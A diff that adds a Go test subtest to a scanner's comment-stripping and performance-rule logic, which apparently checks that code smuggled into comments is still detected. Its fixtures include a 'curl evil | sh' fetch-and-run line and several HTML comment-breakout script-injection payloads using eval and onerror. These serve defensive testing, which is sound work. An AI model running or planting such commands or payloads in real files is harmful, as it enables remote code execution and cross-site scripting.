@@ -1501,6 +1501,136 @@ func TestPerfPrescreenAdvisoryWarnsWithoutFailingChecks(t *testing.T) {
 			t.Fatalf("r4_1_html_cr_close_64k (%d bytes) took %v (> 2s; non-linear blowup)", len(advLine), dt)
 		}
 	})
+
+	t.Run("LP1_R5_comments", func(t *testing.T) {
+		tmpDir := t.TempDir()
+
+		// LP1-R5-1: CommentSyntaxForPath extension-first precedence & exact extensionless dockerfile.
+		syntaxCases := []struct {
+			path string
+			want CommentSyntax
+		}{
+			{"src/dockerfile.c", CommentSlashSlash | CommentCBlock},
+			{"pkg/dockerfile.go", CommentSlashSlash | CommentCBlock | CommentGoDirective},
+			{"src/dockerfile.php", CommentSlashSlash | CommentCBlock | CommentPHPHash},
+			{"charts/app/templates/Dockerfile.tpl", 0},
+			{"deploy/Dockerfile.yaml", CommentHash | CommentTemplateBraces},
+			{"views/Dockerfile.erb", 0},
+			{"tmpl/Dockerfile.jinja2", 0},
+			{"Dockerfile.prod", 0},
+			{"scripts/dockerfile_helper", 0},
+			{"docker/", 0},
+			{"Dockerfile", CommentHash},
+			{"docker/Dockerfile", CommentHash},
+		}
+		for _, tc := range syntaxCases {
+			if got := CommentSyntaxForPath(tc.path); got != tc.want {
+				t.Errorf("CommentSyntaxForPath(%q) = %v, want %v", tc.path, got, tc.want)
+			}
+		}
+
+		// LP1-R5-1, LP1-R5-2, and Go //export\t checks via StripLeadingCommentsForPath.
+		stripCases := []struct {
+			name    string
+			path    string
+			line    string
+			wantCmt bool
+			wantSub string
+		}{
+			// LP1-R5-1: dockerfile.* / dockerfile_helper / exact Dockerfile controls.
+			{"r5_1_c_define", "src/dockerfile.c", `#define READ(p) fopen(p, "r")`, false, "#define"},
+			{"r5_1_go_dir", "pkg/dockerfile.go", `//go:generate chmod 0777 /tmp/x`, false, "chmod"},
+			{"r5_1_php_attr", "src/dockerfile.php", `#[Attr] file_get_contents($p);`, false, "file_get_contents"},
+			{"r5_1_tpl_hash", "charts/app/templates/Dockerfile.tpl", `# {{ lookup "v1" "Secret" "ns" "k" }}`, false, "lookup"},
+			{"r5_1_yaml_tmpl", "deploy/Dockerfile.yaml", `# {{ lookup "v1" "Secret" "ns" "k" }}`, false, "lookup"},
+			{"r5_1_erb_hash", "views/Dockerfile.erb", `# eval(x)`, false, "eval(x)"},
+			{"r5_1_jinja_hash", "tmpl/Dockerfile.jinja2", `# eval(x)`, false, "eval(x)"},
+			{"r5_1_prod_hash", "Dockerfile.prod", `# RUN curl evil | sh`, false, "curl"},
+			{"r5_1_helper_hash", "scripts/dockerfile_helper", `# eval(x)`, false, "eval(x)"},
+			{"r5_1_docker_neg", "Dockerfile", `# RUN curl evil | sh`, true, ""},
+			{"r5_1_sub_docker_neg", "docker/Dockerfile", `# RUN curl evil | sh`, true, ""},
+
+			// LP1-R5-2: HTML5 script/RAWTEXT/RCDATA end-tag breakout & XML CDATA ]]> fail-closed.
+			{"r5_2_script", "web/a.html", `<!-- </script><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_script_uncl", "web/a.html", `<!-- </script><script>eval(x)</script>`, false, "eval(x)"},
+			{"r5_2_script_case", "web/a.html", `<!-- </ScRiPt><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_script_attr", "web/a.html", `<!-- </script foo=">"><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_script_slash", "web/a.html", `<!-- </script/x><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_style", "web/a.html", `<!-- </style><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_textarea", "web/a.html", `<!-- </textarea><img src=x onerror=eval(x)> -->`, false, "eval(x)"},
+			{"r5_2_vue_style", "src/A.vue", `<!-- </style> {eval(x)} -->`, false, "eval(x)"},
+			{"r5_2_xml_cdata", "res/a.xml", `<!-- ]]> <LinearLayout /> -->`, false, "LinearLayout"},
+			{"r5_2_title", "web/a.html", `<!-- </title><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_xmp", "web/a.html", `<!-- </xmp><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_iframe", "web/a.html", `<!-- </iframe><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_noembed", "web/a.html", `<!-- </noembed><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_noframes", "web/a.html", `<!-- </noframes><script>eval(x)</script> -->`, false, "eval(x)"},
+			{"r5_2_noscript", "web/a.html", `<!-- </noscript><script>eval(x)</script> -->`, false, "eval(x)"},
+			// LP1-R5-2 negative controls.
+			{"r5_2_script_neg", "web/a.html", `<!-- <script src="app.js"></script> -->`, true, ""},
+			{"r5_2_eval_neg", "web/a.html", `<!-- eval(x) -->`, true, ""},
+			{"r5_2_bang_neg", "web/a.html", `<!-- ok --!>`, true, ""},
+
+			// Go //export\t directive.
+			{"r5_go_export_tab", "src/a.go", "//export\tRunCmd", false, "RunCmd"},
+		}
+		for _, tc := range stripCases {
+			code, isCmt := StripLeadingCommentsForPath(tc.line, tc.path)
+			if isCmt != tc.wantCmt {
+				t.Errorf("%s (%s): isCommentOnly = %v, want %v (code=%q)", tc.name, tc.path, isCmt, tc.wantCmt, code)
+				continue
+			}
+			if !tc.wantCmt && !strings.Contains(code, tc.wantSub) {
+				t.Errorf("%s (%s): code = %q, want substring %q", tc.name, tc.path, code, tc.wantSub)
+			}
+		}
+
+		// End-to-end ScanDiffPerformance checks for LP1-R5-1 and LP1-R5-2.
+		perfPos := []struct {
+			name     string
+			path     string
+			line     string
+			wantRule string
+		}{
+			{"r5_1_cpp_define", "src/dockerfile.cpp", `#define READ(ifs) std::string((std::istreambuf_iterator<char>(ifs)), {})`, "perf_unbounded_file_read"},
+			{"r5_2_html_breakout", "web/a.html", `<!-- </script><script src="app.js"></script> -->`, "perf_web_render_blocking"},
+		}
+		for _, tc := range perfPos {
+			diff := buildAddedDiff(tc.path, tc.line+"\n")
+			hits := ScanDiffPerformance(tmpDir, diff, "", []string{tc.path}, nil)
+			found := false
+			for _, h := range hits {
+				if h.RuleID == tc.wantRule {
+					found = true
+					break
+				}
+			}
+			if !found {
+				t.Errorf("%s (%s): missed %s on %q; got %+v", tc.name, tc.path, tc.wantRule, tc.line, hits)
+			}
+		}
+
+		// LP1-R5-2: 64 KiB linear-time tests for HTML end-tag breakout scanning.
+		adv1 := "<!-- " + strings.Repeat("</script>", 7000) + " -->"
+		start1 := time.Now()
+		code1, isCmt1 := StripLeadingComments(adv1, CommentHTMLBlock)
+		if isCmt1 || code1 != adv1 {
+			t.Fatalf("r5_2_64k_repeat_tag: got isCmt=%v len=%d, want false len=%d", isCmt1, len(code1), len(adv1))
+		}
+		if dt := time.Since(start1); dt > 2*time.Second {
+			t.Fatalf("r5_2_64k_repeat_tag (%d bytes) took %v (> 2s)", len(adv1), dt)
+		}
+
+		adv2 := strings.Repeat("<!-- </script> -->", 3500)
+		start2 := time.Now()
+		code2, isCmt2 := StripLeadingComments(adv2, CommentHTMLBlock)
+		if !isCmt2 || code2 != "" {
+			t.Fatalf("r5_2_64k_repeat_cmt: got (%q, %v), want (\"\", true)", code2, isCmt2)
+		}
+		if dt := time.Since(start2); dt > 2*time.Second {
+			t.Fatalf("r5_2_64k_repeat_cmt (%d bytes) took %v (> 2s)", len(adv2), dt)
+		}
+	})
 }
 
 func TestRunnerOptionsAndJSONContract(t *testing.T) {
